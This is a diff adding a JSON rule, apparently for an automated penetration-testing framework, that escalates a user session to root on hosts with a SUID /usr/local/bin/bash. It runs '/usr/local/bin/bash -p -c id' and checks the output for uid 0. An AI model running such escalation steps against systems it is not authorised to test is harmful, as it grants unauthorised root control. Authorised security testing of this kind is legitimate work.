@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUID-BASH-001",
+  "name": "SUID bash yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "suid",
+    "gtfobins",
+    "bash"
+  ],
+  "oracle": "stdout contains an id record whose real or effective uid is 0 after the SUID payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/bash/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.suid",
+        "op": "contains",
+        "value": "/usr/local/bin/bash"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "/usr/local/bin/bash -p -c id",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "(?m)^uid=\\d+\\([^)]*\\)[^\\n]*"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
